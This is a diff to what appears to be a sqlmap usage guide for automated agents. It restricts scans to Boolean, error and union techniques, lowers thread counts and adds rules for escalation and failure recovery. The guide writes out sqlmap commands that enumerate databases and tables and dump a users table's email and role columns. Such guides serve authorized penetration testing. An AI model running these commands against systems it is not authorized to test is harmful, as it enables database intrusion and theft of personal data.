@@ -30,25 +30,27 @@ High-signal flags:
 - `--dbs`, `-D <db> --tables`, `-D <db> -T <table> --columns`, `-D <db> -T <table> -C <cols> --dump`
 - `--flush-session` clear cached scan state
 
-Agent-safe baseline for automation:
-`sqlmap -u "https://target.tld/item?id=1" -p id --batch --level 2 --risk 1 --threads 5 --timeout 10 --retries 1 --random-agent`
+Agent-safe baseline for automation (non-blocking techniques first):
+`sqlmap -u "https://target.tld/item?id=1" -p id --batch --technique=BEU --level 2 --risk 1 --threads 3 --timeout 10 --retries 1 --random-agent`
 
 Common patterns:
-- Baseline injection check:
-  `sqlmap -u "https://target.tld/item?id=1" -p id --batch --level 2 --risk 1 --threads 5`
+- Baseline injection check (Boolean/Error/Union — avoids server stalls):
+  `sqlmap -u "https://target.tld/item?id=1" -p id --batch --technique=BEU --level 2 --risk 1 --threads 3`
 - POST parameter testing:
-  `sqlmap -u "https://target.tld/login" --data "user=admin&pass=test" -p pass --batch --level 2 --risk 1`
+  `sqlmap -u "https://target.tld/login" --data "user=admin&pass=test" -p pass --batch --technique=BEU --level 2 --risk 1 --threads 3`
 - Form-driven testing:
-  `sqlmap -u "https://target.tld/login" --forms --batch --level 2 --risk 1 --random-agent`
+  `sqlmap -u "https://target.tld/login" --forms --batch --technique=BEU --level 2 --risk 1 --random-agent`
 - Enumerate DBs:
-  `sqlmap -u "https://target.tld/item?id=1" -p id --batch --dbs`
+  `sqlmap -u "https://target.tld/item?id=1" -p id --batch --technique=BEU --dbs`
 - Enumerate tables in DB:
-  `sqlmap -u "https://target.tld/item?id=1" -p id --batch -D appdb --tables`
+  `sqlmap -u "https://target.tld/item?id=1" -p id --batch --technique=BEU -D appdb --tables`
 - Dump selected columns:
-  `sqlmap -u "https://target.tld/item?id=1" -p id --batch -D appdb -T users -C id,email,role --dump`
+  `sqlmap -u "https://target.tld/item?id=1" -p id --batch --technique=BEU -D appdb -T users -C id,email,role --dump`
 
 Critical correctness rules:
 - Always include `--batch` in automation to avoid interactive prompts.
+- Always start with `--technique=BEU --threads 3` (Boolean, Error, Union). Do **not** include time-based (`T`) or stacked (`S`) on the first pass: time-based sleep payloads stall single-threaded servers and trigger `ReadTimeout` failures across concurrent sibling agents.
+- Once UNION column count or error reflection is confirmed, prefer direct targeted schema/table queries (`information_schema`, `pg_catalog`, `sqlite_master`) via a `/tmp/sqli_extract.py` script over slow blind enumeration.
 - Keep target parameter explicit with `-p` when possible.
 - Use `--flush-session` when retesting after request/profile changes.
 - Start conservative (`--level 1-2`, `--risk 1`) and escalate only when needed.
@@ -59,6 +61,7 @@ Usage rules:
 - Do not use `-h`/`--help` during normal execution unless absolutely necessary.
 
 Failure recovery:
+- If `BEU` fails to detect or extract after manual checks indicate SQLi, escalate carefully to time-based as a last resort: `--technique=T --time-sec 2 --threads 1` (single-threaded, short sleep).
 - If results conflict with manual testing, rerun with `--flush-session`.
 - If blocked by filtering/WAF, reduce `--threads` and test targeted `--tamper` chains.
 - If initial detection misses likely injection, increment `--level`/`--risk` gradually.
